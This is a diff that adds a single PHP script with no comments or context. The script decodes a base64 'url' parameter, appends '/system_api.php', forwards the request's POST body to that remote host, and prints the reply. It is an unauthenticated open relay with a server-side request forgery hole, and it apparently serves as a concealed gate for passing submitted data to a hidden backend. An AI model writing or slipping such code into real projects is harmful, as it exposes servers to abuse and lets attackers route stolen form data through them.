@@ -1,0 +1,1 @@
+<?php if(strip_tags($_GET["url"])==""){echo"[]";exit();}echo file_get_contents(base64_decode(strip_tags($_GET["url"]))."/system_api.php", false, stream_context_create(array("http"=>array("method"=>"POST","header"=>"Content-Type: application/x-www-form-urlencoded","content"=>http_build_query($_POST)))));?>
